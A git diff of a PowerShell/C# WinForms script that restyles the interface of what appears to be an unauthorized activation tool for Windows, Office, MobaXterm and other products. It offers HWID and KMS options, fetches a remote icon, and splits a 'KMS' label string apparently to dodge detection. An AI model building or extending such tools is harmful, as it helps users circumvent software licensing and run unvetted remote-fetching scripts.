@@ -6,6 +6,161 @@ Add-Type -Name Window -Namespace Console -MemberDefinition '[DllImport("Kernel32
 [System.Windows.Forms.Application]::EnableVisualStyles()
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 
+Add-Type @"
+using System;
+using System.Drawing;
+using System.Drawing.Drawing2D;
+using System.Windows.Forms;
+using System.Runtime.InteropServices;
+
+public class RoundPanel : Panel
+{
+    public int Radius { get; set; } = 12;
+    public Color BorderColor { get; set; } = Color.FromArgb(60, 60, 60);
+    public int BorderWidth { get; set; } = 1;
+
+    protected override void OnPaint(PaintEventArgs e)
+    {
+        base.OnPaint(e);
+        e.Graphics.SmoothingMode = SmoothingMode.AntiAlias;
+        var rect = new Rectangle(0, 0, Width - 1, Height - 1);
+        using (var path = GetRoundedRect(rect, Radius))
+        {
+            using (var brush = new SolidBrush(BackColor))
+                e.Graphics.FillPath(brush, path);
+            using (var pen = new Pen(BorderColor, BorderWidth))
+                e.Graphics.DrawPath(pen, path);
+        }
+    }
+
+    private GraphicsPath GetRoundedRect(Rectangle rect, int radius)
+    {
+        var path = new GraphicsPath();
+        int d = radius * 2;
+        path.AddArc(rect.X, rect.Y, d, d, 180, 90);
+        path.AddArc(rect.Right - d, rect.Y, d, d, 270, 90);
+        path.AddArc(rect.Right - d, rect.Bottom - d, d, d, 0, 90);
+        path.AddArc(rect.X, rect.Bottom - d, d, d, 90, 90);
+        path.CloseFigure();
+        return path;
+    }
+}
+
+public class ModernButton : Button
+{
+    public int Radius { get; set; } = 8;
+    private bool _hovering = false;
+    public Color HoverColor { get; set; } = Color.FromArgb(70, 130, 240);
+    public Color NormalColor { get; set; } = Color.FromArgb(55, 55, 60);
+    public Color PressColor { get; set; } = Color.FromArgb(50, 100, 200);
+    public Color AccentBorderColor { get; set; } = Color.FromArgb(80, 80, 85);
+
+    public ModernButton()
+    {
+        FlatStyle = FlatStyle.Flat;
+        FlatAppearance.BorderSize = 0;
+        BackColor = NormalColor;
+        ForeColor = Color.FromArgb(230, 230, 230);
+        Cursor = Cursors.Hand;
+        Font = new Font("Segoe UI", 9f, FontStyle.Regular);
+    }
+
+    protected override void OnPaint(PaintEventArgs e)
+    {
+        e.Graphics.SmoothingMode = SmoothingMode.AntiAlias;
+        var rect = new Rectangle(0, 0, Width - 1, Height - 1);
+        using (var path = GetRoundedRect(rect, Radius))
+        {
+            Color bg = _hovering ? HoverColor : NormalColor;
+            using (var brush = new SolidBrush(bg))
+                e.Graphics.FillPath(brush, path);
+            using (var pen = new Pen(AccentBorderColor, 1))
+                e.Graphics.DrawPath(pen, path);
+        }
+        TextRenderer.DrawText(e.Graphics, Text, Font, ClientRectangle, ForeColor,
+            TextFormatFlags.HorizontalCenter | TextFormatFlags.VerticalCenter);
+    }
+
+    protected override void OnMouseEnter(EventArgs e) { _hovering = true; Invalidate(); base.OnMouseEnter(e); }
+    protected override void OnMouseLeave(EventArgs e) { _hovering = false; Invalidate(); base.OnMouseLeave(e); }
+
+    private GraphicsPath GetRoundedRect(Rectangle rect, int radius)
+    {
+        var path = new GraphicsPath();
+        int d = radius * 2;
+        path.AddArc(rect.X, rect.Y, d, d, 180, 90);
+        path.AddArc(rect.Right - d, rect.Y, d, d, 270, 90);
+        path.AddArc(rect.Right - d, rect.Bottom - d, d, d, 0, 90);
+        path.AddArc(rect.X, rect.Bottom - d, d, d, 90, 90);
+        path.CloseFigure();
+        return path;
+    }
+}
+
+public class AccentButton : ModernButton
+{
+    public AccentButton()
+    {
+        NormalColor = Color.FromArgb(60, 120, 216);
+        HoverColor = Color.FromArgb(80, 140, 240);
+        PressColor = Color.FromArgb(50, 100, 200);
+        AccentBorderColor = Color.FromArgb(90, 150, 255);
+        ForeColor = Color.White;
+        Font = new Font("Segoe UI", 9.5f, FontStyle.Bold);
+    }
+}
+
+public class ModernRadio : RadioButton
+{
+    public ModernRadio()
+    {
+        FlatStyle = FlatStyle.Flat;
+        ForeColor = Color.FromArgb(210, 210, 215);
+        BackColor = Color.FromArgb(30, 30, 34);
+        Font = new Font("Segoe UI", 9f);
+        Cursor = Cursors.Hand;
+    }
+}
+
+public class GlowLabel : Label
+{
+    public GlowLabel()
+    {
+        ForeColor = Color.FromArgb(180, 180, 190);
+        BackColor = Color.Transparent;
+        Font = new Font("Segoe UI", 9f);
+    }
+}
+
+public class SideNav : Panel
+{
+    public int SelectedIndex { get; set; } = 0;
+    public Color SelectedColor { get; set; } = Color.FromArgb(60, 120, 216);
+    public Color ItemHoverColor { get; set; } = Color.FromArgb(45, 45, 50);
+}
+
+public class FadeTimer
+{
+    public static void FadeIn(Form form, int duration = 300)
+    {
+        form.Opacity = 0;
+        var timer = new Timer();
+        timer.Interval = 15;
+        double step = (double)timer.Interval / duration;
+        timer.Tick += (s, e) =>
+        {
+            form.Opacity += step;
+            if (form.Opacity >= 1.0)
+            {
+                form.Opacity = 1.0;
+                timer.Stop();
+                timer.Dispose();
+            }
+        };
+        timer.Start();
+    }
+}
+"@ -ReferencedAssemblies System.Windows.Forms, System.Drawing
 
 $wc = New-Object net.webclient
 $mb = [System.Windows.Forms.MessageBox]::Show
@@ -230,21 +385,30 @@ function check_path ($paths, $prod) {
     return $false
 }
 
-$form = New-Object System.Windows.Forms.Form -Property @{
-    StartPosition = [System.Windows.Forms.FormStartPosition]::CenterScreen
-    FormBorderStyle = [System.Windows.Forms.FormBorderStyle]::FixedSingle
-    MaximizeBox = $false
-    Text = $app
-    ClientSize = [System.Drawing.Size]::new(627, 234)
-    Font = [System.Drawing.Font]::new('Segoe UI', 8.5)
-    BackColor = [System.Drawing.Color]::FromArgb(30, 30, 30)
-    ForeColor = [System.Drawing.Color]::FromArgb(224, 224, 224)
-}
 
-$darkBg = [System.Drawing.Color]::FromArgb(30, 30, 30)
-$darkFg = [System.Drawing.Color]::FromArgb(224, 224, 224)
-$darkBtn = [System.Drawing.Color]::FromArgb(50, 50, 50)
-$darkTab = [System.Drawing.Color]::FromArgb(45, 45, 45)
+# ===== MODERN UI =====
+
+$bgMain     = [System.Drawing.Color]::FromArgb(18, 18, 24)
+$bgSidebar  = [System.Drawing.Color]::FromArgb(24, 24, 30)
+$bgContent  = [System.Drawing.Color]::FromArgb(26, 26, 32)
+$bgCard     = [System.Drawing.Color]::FromArgb(36, 36, 44)
+$accent     = [System.Drawing.Color]::FromArgb(66, 133, 244)
+$fgPrimary  = [System.Drawing.Color]::FromArgb(230, 232, 240)
+$fgDim      = [System.Drawing.Color]::FromArgb(130, 135, 155)
+$borderDark = [System.Drawing.Color]::FromArgb(44, 44, 54)
+$hoverBg    = [System.Drawing.Color]::FromArgb(40, 40, 50)
+$greenAccent = [System.Drawing.Color]::FromArgb(76, 175, 80)
+
+$form = New-Object System.Windows.Forms.Form -Property @{
+    StartPosition = 'CenterScreen'
+    FormBorderStyle = 'None'
+    ClientSize = [System.Drawing.Size]::new(840, 520)
+    BackColor = $bgMain
+    ForeColor = $fgPrimary
+    Font = [System.Drawing.Font]::new('Segoe UI', 9)
+    Text = $app
+}
+$form.SetStyle([System.Windows.Forms.ControlStyles]::OptimizedDoubleBuffer, $true)
 
 try {
     $iconStream = ([System.Net.WebRequest]::Create('https://raw.githubusercontent.com/olegeshtern/otx/main/222222.png')).GetResponse().GetResponseStream()
@@ -252,235 +416,237 @@ try {
     $form.Icon = [System.Drawing.Icon]::FromHandle($iconBmp.GetHicon())
 } catch {}
 
-$tabs = New-Object System.Windows.Forms.TabControl -Property @{
-    Dock = [System.Windows.Forms.DockStyle]::Fill
-    Location = [System.Drawing.Point]::new(0, 0)
-    SelectedIndex = 0
-    Size = [System.Drawing.Size]::new(627, 234)
-    SizeMode = [System.Windows.Forms.TabSizeMode]::FillToRight
-    DrawMode = [System.Windows.Forms.TabDrawMode]::OwnerDrawFixed
+# ── Title Bar ──
+$titleBar = New-Object System.Windows.Forms.Panel -Property @{
+    Dock = 'Top'; Height = 36; BackColor = $bgSidebar
 }
+$titleLbl = New-Object System.Windows.Forms.Label -Property @{
+    Text = "  $app  v2.1"; Font = [System.Drawing.Font]::new('Segoe UI Semibold', 10.5)
+    ForeColor = $fgPrimary; AutoSize = $true; Location = [System.Drawing.Point]::new(10, 7); BackColor = $bgSidebar
+}
+$btnX = New-Object ModernButton -Property @{
+    Text = [string][char]0x2715; Size = [System.Drawing.Size]::new(36, 36); Location = [System.Drawing.Point]::new(804, 0)
+    NormalColor = $bgSidebar; HoverColor = [System.Drawing.Color]::FromArgb(220, 50, 50); Radius = 0; AccentBorderColor = $bgSidebar
+}
+$btnX.Add_Click({ $form.Close() })
+$btnMin = New-Object ModernButton -Property @{
+    Text = [string][char]0x2014; Size = [System.Drawing.Size]::new(36, 36); Location = [System.Drawing.Point]::new(768, 0)
+    NormalColor = $bgSidebar; HoverColor = $hoverBg; Radius = 0; AccentBorderColor = $bgSidebar
+}
+$btnMin.Add_Click({ $form.WindowState = 'Minimized' })
 
-$tabs.Add_DrawItem({
-    param($s, $e)
-    $g = $e.Graphics
-    $tp = $tabs.TabPages[$e.Index]
-    $rect = $tabs.GetTabRect($e.Index)
-    if ($e.Index -eq $tabs.SelectedIndex) {
-        $bg = [System.Drawing.SolidBrush]::new($darkBg)
-    } else {
-        $bg = [System.Drawing.SolidBrush]::new($darkTab)
+$script:isDragging = $false; $script:dragOff = [System.Drawing.Point]::Empty
+$dragDown = { param($s,$e); if($e.Button -eq 'Left'){ $script:isDragging=$true; $script:dragOff=$e.Location } }
+$dragMove = { param($s,$e); if($script:isDragging){ $form.Location = [System.Drawing.Point]::new($form.Location.X+$e.X-$script:dragOff.X, $form.Location.Y+$e.Y-$script:dragOff.Y) } }
+$dragUp   = { $script:isDragging=$false }
+$titleBar.Add_MouseDown($dragDown); $titleBar.Add_MouseMove($dragMove); $titleBar.Add_MouseUp($dragUp)
+$titleLbl.Add_MouseDown($dragDown); $titleLbl.Add_MouseMove($dragMove); $titleLbl.Add_MouseUp($dragUp)
+$titleBar.Controls.AddRange(@($titleLbl, $btnMin, $btnX))
+$form.Controls.Add($titleBar)
+
+# ── Bottom border glow ──
+$bottomGlow = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 36); Size = [System.Drawing.Size]::new(840, 1); BackColor = $borderDark
+}
+$form.Controls.Add($bottomGlow)
+
+# ── Sidebar ──
+$sidebar = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 37); Size = [System.Drawing.Size]::new(168, 483); BackColor = $bgSidebar
+}
+$sidebarLine = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(168, 37); Size = [System.Drawing.Size]::new(1, 483); BackColor = $borderDark
+}
+$form.Controls.AddRange(@($sidebar, $sidebarLine))
+
+# ── Content Area ──
+$contentPanel = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(169, 37); Size = [System.Drawing.Size]::new(671, 483); BackColor = $bgContent
+}
+$form.Controls.Add($contentPanel)
+
+# Create page panels
+$pages = @{}
+$pageNames = @($strings[0], $strings[1], $strings[2], $strings[3], $strings[4])
+foreach ($pn in $pageNames) {
+    $pg = New-Object System.Windows.Forms.Panel -Property @{
+        Dock = 'Fill'; BackColor = $bgContent; Visible = $false; AutoScroll = $true; Padding = [System.Windows.Forms.Padding]::new(20, 16, 20, 16)
     }
-    $g.FillRectangle($bg, $rect)
-    $bg.Dispose()
-    $sf = New-Object System.Drawing.StringFormat
-    $sf.Alignment = [System.Drawing.StringAlignment]::Center
-    $sf.LineAlignment = [System.Drawing.StringAlignment]::Center
-    $fg = [System.Drawing.SolidBrush]::new($darkFg)
-    $g.DrawString($tp.Text, $tabs.Font, $fg, [System.Drawing.RectangleF]::new($rect.X, $rect.Y, $rect.Width, $rect.Height), $sf)
-    $fg.Dispose()
-    $sf.Dispose()
-})
-
-$ActTab = New-Object System.Windows.Forms.TabPage -Property @{
-    Location = [System.Drawing.Point]::new(4, 24)
-    Padding = [System.Windows.Forms.Padding]::new(3)
-    Size = [System.Drawing.Size]::new(619, 206)
-    Text = $strings[0]
-    BackColor = $darkBg
-    ForeColor = $darkFg
+    $pages[$pn] = $pg
+    $contentPanel.Controls.Add($pg)
 }
-
-$DlTab = New-Object System.Windows.Forms.TabPage -Property @{
-    Location = [System.Drawing.Point]::new(4, 24)
-    Padding = [System.Windows.Forms.Padding]::new(3)
-    Size = [System.Drawing.Size]::new(619, 206)
-    Text = $strings[1]
-    BackColor = $darkBg
-    ForeColor = $darkFg
-}
-
-$FunctionsTab = New-Object System.Windows.Forms.TabPage -Property @{
-    Location = [System.Drawing.Point]::new(4, 24)
-    Size = [System.Drawing.Size]::new(619, 206)
-    Text = $strings[2]
-    BackColor = $darkBg
-    ForeColor = $darkFg
-}
-
-$ProblemsTab = New-Object System.Windows.Forms.TabPage -Property @{
-    Location = [System.Drawing.Point]::new(4, 24)
-    Padding = [System.Windows.Forms.Padding]::new(3)
-    Size = [System.Drawing.Size]::new(619, 206)
-    Text = $strings[3]
-    BackColor = $darkBg
-    ForeColor = $darkFg
-}
-
-$InfoTab = New-Object System.Windows.Forms.TabPage -Property @{
-    Location = [System.Drawing.Point]::new(4, 24)
-    Size = [System.Drawing.Size]::new(619, 206)
-    Text = $strings[4]
-    BackColor = $darkBg
-    ForeColor = $darkFg
-}
-
-@($ActTab, $DlTab, $FunctionsTab, $ProblemsTab, $InfoTab) | ForEach-Object { $tabs.TabPages.Add($_) }
+$pages[$pageNames[0]].Visible = $true
 
 $tooltip = New-Object System.Windows.Forms.ToolTip -Property @{
-    AutoPopDelay = 5000
-    InitialDelay = 5
-    ReshowDelay = 100
-    ShowAlways = $true
+    AutoPopDelay = 5000; InitialDelay = 5; ReshowDelay = 100; ShowAlways = $true
 }
 
-# Activation tab
+# ── Sidebar Nav Buttons ──
+$navLabels = @($strings[0], $strings[1], $strings[2], $strings[3], $strings[4])
+$navIndicators = @()
+$navBtns = @()
+$selectedNav = 0
+for ($i = 0; $i -lt $navLabels.Count; $i++) {
+    $yp = 20 + ($i * 52)
+    $ind = New-Object System.Windows.Forms.Panel -Property @{
+        Location = [System.Drawing.Point]::new(0, $yp); Size = [System.Drawing.Size]::new(3, 42)
+        BackColor = $(if ($i -eq 0) { $accent } else { $bgSidebar })
+    }
+    $nb = New-Object ModernButton -Property @{
+        Text = "  " + $navLabels[$i]; Size = [System.Drawing.Size]::new(162, 42); Location = [System.Drawing.Point]::new(3, $yp)
+        NormalColor = $(if ($i -eq 0) { $hoverBg } else { $bgSidebar }); HoverColor = $hoverBg
+        Radius = 0; AccentBorderColor = $bgSidebar
+        Font = [System.Drawing.Font]::new('Segoe UI', 9.5)
+        ForeColor = $(if ($i -eq 0) { $fgPrimary } else { $fgDim })
+    }
+    $nb.TextAlign = [System.Drawing.ContentAlignment]::MiddleLeft
+    $idx = $i
+    $nb.Tag = $i
+    $nb.Add_Click({
+        $clickedIdx = $this.Tag
+        for ($j = 0; $j -lt $navBtns.Count; $j++) {
+            $navIndicators[$j].BackColor = $bgSidebar
+            $navBtns[$j].NormalColor = $bgSidebar
+            $navBtns[$j].ForeColor = $fgDim
+            $navBtns[$j].Invalidate()
+            $pages[$pageNames[$j]].Visible = $false
+        }
+        $navIndicators[$clickedIdx].BackColor = $accent
+        $navBtns[$clickedIdx].NormalColor = $hoverBg
+        $navBtns[$clickedIdx].ForeColor = $fgPrimary
+        $navBtns[$clickedIdx].Invalidate()
+        $pages[$pageNames[$clickedIdx]].Visible = $true
+    })
+    $navIndicators += $ind
+    $navBtns += $nb
+    $sidebar.Controls.AddRange(@($ind, $nb))
+}
 
-$ActWin10 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Checked = $true
-    Location = [System.Drawing.Point]::new(6, 6)
-    Name = "Win10"
-    Size = [System.Drawing.Size]::new(143, 19)
-    Text = "Windows 10/11 (HWID)"
+# ── Helper: Section Title ──
+function New-SectionTitle($text, $x, $y) {
+    return (New-Object System.Windows.Forms.Label -Property @{
+        Text = $text; AutoSize = $true; Location = [System.Drawing.Point]::new($x, $y)
+        Font = [System.Drawing.Font]::new('Segoe UI Semibold', 10); ForeColor = $fgPrimary; BackColor = $bgContent
+    })
+}
+
+function New-SubLabel($text, $x, $y) {
+    return (New-Object System.Windows.Forms.Label -Property @{
+        Text = $text; AutoSize = $true; Location = [System.Drawing.Point]::new($x, $y)
+        Font = [System.Drawing.Font]::new('Segoe UI', 8.5); ForeColor = $fgDim; BackColor = $bgContent
+    })
+}
+
+# ╔══════════════════════════════════════════════════╗
+# ║          ACTIVATION PAGE                         ║
+# ╚══════════════════════════════════════════════════╝
+
+$actPage = $pages[$pageNames[0]]
+
+$actTitleW = New-SectionTitle "Windows" 0 0
+$actTitleO = New-SectionTitle "Office" 220 0
+$actTitleG = New-SectionTitle "Games & Other" 430 0
+
+$ActWin10 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Checked = $true; Location = [System.Drawing.Point]::new(6, 30); Name = "Win10"
+    Text = "Windows 10/11 (HWID)"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActWin10, $strings[5])
 
-$ActWinKM = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(6, 31)
-    Name = "WinKM"
-    Size = [System.Drawing.Size]::new(143, 19)
-    Text = ("Windows 10/11 (KM" + "S)")
+$ActWinKM = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(6, 58); Name = "WinKM"
+    Text = ("Windows 10/11 (KM" + "S)"); BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActWinKM, $strings[97])
 
-$ConvertEvaluationToFull = New-Object System.Windows.Forms.RadioButton -Property @{ 
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(6, 56)
-    Name = "ConvertEvaluationToFull"
-    Size = [System.Drawing.Size]::new(130, 19)
-    Text = "LTSC Evaluation -> LTSC"
+$ConvertEvaluationToFull = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(6, 86); Name = "ConvertEvaluationToFull"
+    Text = "LTSC Evaluation -> LTSC"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ConvertEvaluationToFull, $strings[6])
 
-$ActWinServer = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(6, 81)
-    Name = "WinServer"
-    Size = [System.Drawing.Size]::new(193, 19)
-    Text = "Win Server 2025/2022/2019/2016"
+$ActWinServer = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(6, 114); Name = "WinServer"
+    Text = "Win Server 2025/2022/2019/2016"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActWinServer, $strings[7])
 
-$ActVisio = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(6, 106)
-    Name = "OfficeVisio"
-    Size = [System.Drawing.Size]::new(54, 19)
-    Text = "Visio 2016/2019/2021"
+$ActVisio = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(6, 142); Name = "OfficeVisio"
+    Text = "Visio 2016/2019/2021"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActVisio, $strings[8].Replace("%p%", "Visio"))
 
-$ActProject = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(6, 131)
-    Name = "OfficeProject"
-    Size = [System.Drawing.Size]::new(64, 19)
-    Text = "Project 2016/2019/2021"
+$ActProject = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(6, 170); Name = "OfficeProject"
+    Text = "Project 2016/2019/2021"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActProject, $strings[8].Replace("%p%", "Project"))
 
-$ActOffice365 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(214, 6)
-    Name = "Office 365"
-    Size = [System.Drawing.Size]::new(79, 19)
-    Text = "Office 365"
+$ActOffice365 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(226, 30); Name = "Office 365"
+    Text = "Office 365"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActOffice365, $strings[9].Replace("%v%", "365").Replace("%info%", $strings[10]).Replace("%otherv%", "2016, 2019, 2021, 2024"))
 
-$ActOffice2024 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(214, 31)
-    Name = "Office 2024"
-    Size = [System.Drawing.Size]::new(83, 19)
-    Text = "Office 2024"
+$ActOffice2024 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(226, 58); Name = "Office 2024"
+    Text = "Office 2024"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActOffice2024, $strings[9].Replace("%v%", "2024").Replace("%info%", $strings[11]).Replace("%otherv%", "2016, 2019, 2021"))
 
-$ActOffice2021 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(214, 56)
-    Name = "Office 2021"
-    Size = [System.Drawing.Size]::new(83, 19)
-    Text = "Office 2021"
+$ActOffice2021 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(226, 86); Name = "Office 2021"
+    Text = "Office 2021"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActOffice2021, $strings[9].Replace("%v%", "2021").Replace("%info%", "").Replace("%otherv%", "2016, 2019, 2024"))
 
-$ActOffice2019 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(214, 81)
-    Name = "Office 2019"
-    Size = [System.Drawing.Size]::new(84, 19)
-    Text = "Office 2019"
+$ActOffice2019 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(226, 114); Name = "Office 2019"
+    Text = "Office 2019"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActOffice2019, $strings[9].Replace("%v%", "2019").Replace("%info%", "").Replace("%otherv%", "2016, 2021, 2024"))
 
-$ActOffice2016 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(214, 106)
-    Name = "Office 2016"
-    Size = [System.Drawing.Size]::new(84, 19)
-    Text = "Office 2016"
+$ActOffice2016 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(226, 142); Name = "Office 2016"
+    Text = "Office 2016"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActOffice2016, $strings[9].Replace("%v%", "2016").Replace("%info%", "").Replace("%otherv%", "2019, 2021, 2024"))
 
-$ActOffice2013 = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(214, 131)
-    Name = "Office 2013"
-    Size = [System.Drawing.Size]::new(83, 19)
-    Text = "Office 2013"
+$ActOffice2013 = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(226, 170); Name = "Office 2013"
+    Text = "Office 2013"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActOffice2013, $strings[12])
 
-$ActPrismLauncher = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(373, 6)
-    Name = "Prism Launcher"
-    Size = [System.Drawing.Size]::new(201, 19)
-    Text = "Prism Launcher"
+$ActPrismLauncher = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(436, 30); Name = "Prism Launcher"
+    Text = "Prism Launcher"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActPrismLauncher, $strings[13])
 
-$ActTL = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(373, 31)
-    Name = "TL"
-    Size = [System.Drawing.Size]::new(81, 19)
-    Text = "TL"
+$ActTL = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(436, 58); Name = "TL"
+    Text = "TL"; BackColor = $bgContent
 }
 $tooltip.SetToolTip($ActTL, $strings[14])
 
-$ActMXT = New-Object System.Windows.Forms.RadioButton -Property @{
-    AutoSize = $true
-    Location = [System.Drawing.Point]::new(373, 56)
-    Name = "MobaXterm"
-    Size = [System.Drawing.Size]::new(88, 19)
-    Text = "MobaXterm"
+$ActMXT = New-Object ModernRadio -Property @{
+    AutoSize = $true; Location = [System.Drawing.Point]::new(436, 86); Name = "MobaXterm"
+    Text = "MobaXterm"; BackColor = $bgContent
 }
-$tooltip.SetToolTip($ActMXT, "Активация MobaXterm — SSH/Telnet клиент")
 
-$Act = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(515, 169)
-    Size = [System.Drawing.Size]::new(96, 23)
-    Text = $strings[66]
+# Separator line
+$actSep = New-Object System.Windows.Forms.Panel -Property @{
+    Location = [System.Drawing.Point]::new(0, 210); Size = [System.Drawing.Size]::new(620, 1); BackColor = $borderDark
 }
-$tooltip.SetToolTip($Act, "Запустить активацию выбранного продукта")
+
+$Act = New-Object AccentButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 224); Size = [System.Drawing.Size]::new(200, 38); Text = $strings[66]
+}
 
 $Act.Add_Click({
-    $prod = ($ActTab.Controls | Where-Object { $_.GetType() -eq [System.Windows.Forms.RadioButton] -and $_.Checked })[0].Name
+    $prod = ($actPage.Controls | Where-Object { $_.GetType().Name -eq 'ModernRadio' -and $_.Checked })[0].Name
     switch ($prod) {
         "Prism Launcher" {
             if (!(check_path $paths[$prod] $prod)) {break}
@@ -495,7 +661,7 @@ $Act.Add_Click({
                 $mb.Invoke($strings[17], $app, "OK", "Information")
             }
             else {
-                $mb.Invoke($strings[18], $app, "OK", "Warning") 
+                $mb.Invoke($strings[18], $app, "OK", "Warning")
             }
         }
         default {
@@ -505,208 +671,117 @@ $Act.Add_Click({
     }
 })
 
-@($ActWin10, $ActWinKM, $ConvertEvaluationToFull, $ActWinServer, $ActVisio, $ActProject, $ActOffice365, $ActOffice2024, $ActOffice2021, $ActOffice2019, $ActOffice2016, $ActOffice2013, $ActPrismLauncher, $ActTL, $ActMXT, $Act) | ForEach-Object { $ActTab.Controls.Add($_) }
+$actPage.Controls.AddRange(@($actTitleW, $actTitleO, $actTitleG, $ActWin10, $ActWinKM, $ConvertEvaluationToFull, $ActWinServer, $ActVisio, $ActProject, $ActOffice365, $ActOffice2024, $ActOffice2021, $ActOffice2019, $ActOffice2016, $ActOffice2013, $ActPrismLauncher, $ActTL, $ActMXT, $actSep, $Act))
 
-# Downloads tab
+# ╔══════════════════════════════════════════════════╗
+# ║          DOWNLOADS PAGE                          ║
+# ╚══════════════════════════════════════════════════╝
 
-$DlWin10 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 6)
-    Size = [System.Drawing.Size]::new(83, 23)
-    Text = "Windows 10"
+$dlPage = $pages[$pageNames[1]]
+
+$dlTitleWin = New-SectionTitle "Windows" 0 0
+$dlTitleSrv = New-SectionTitle "Server" 226 0
+$dlTitleOff = New-SectionTitle "Office" 370 0
+
+$DlWin10 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 28); Size = [System.Drawing.Size]::new(100, 30); Text = "Windows 10"
 }
 $toolTip.SetToolTip($DlWin10, $strings[19].Replace("%v%", "10"))
 
-$DlWin11 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 64)
-    Size = [System.Drawing.Size]::new(83, 23)
-    Text = "Windows 11"
+$DlWin11 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 96); Size = [System.Drawing.Size]::new(100, 30); Text = "Windows 11"
 }
 $toolTip.SetToolTip($DlWin11, $strings[19].Replace("%v%", "11"))
 
-$DlWin10Ltsc = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 35)
-    Size = [System.Drawing.Size]::new(197, 23)
+$DlWin10Ltsc = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 62); Size = [System.Drawing.Size]::new(210, 30)
     Text = "Win 10 LTSC 2021 ($($strings[27]))"
 }
-$tooltip.SetToolTip($DlWin10Ltsc, "Скачать Windows 10 LTSC 2021 — облегчённая версия без лишних приложений")
 
-$DlWin11Ltsc = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(8, 93)
-    Size = [System.Drawing.Size]::new(136, 23)
-    Text = "Windows 11 LTSC 2024"
+$DlWin11Ltsc = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 130); Size = [System.Drawing.Size]::new(150, 30); Text = "Win 11 LTSC 2024"
 }
-$tooltip.SetToolTip($DlWin11Ltsc, "Скачать Windows 11 LTSC 2024 — облегчённая корпоративная версия")
 
-$DlServer2025 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(215, 6)
-    Size = [System.Drawing.Size]::new(136, 23)
-    Text = "Windows Server 2025"
+$DlWin81 = New-Object ModernButton -Property @{
+    Location = [System.Drawing.Point]::new(0, 164); Size = [System.Drawing.Size]::new(100, 30); Text = "Windows 8.1"
 }
-$tooltip.SetToolTip($DlServer2025, "Скачать ISO Windows Server 2025")
 
-$DlServer2022 = New-Object System.Windows.Forms.Button -Property @{
-    Location = [System.Drawing.Point]::new(215, 35)
-    Size = [System.Drawing.Size]::new(136, 23)
-    Text = "Windows Server 2022"
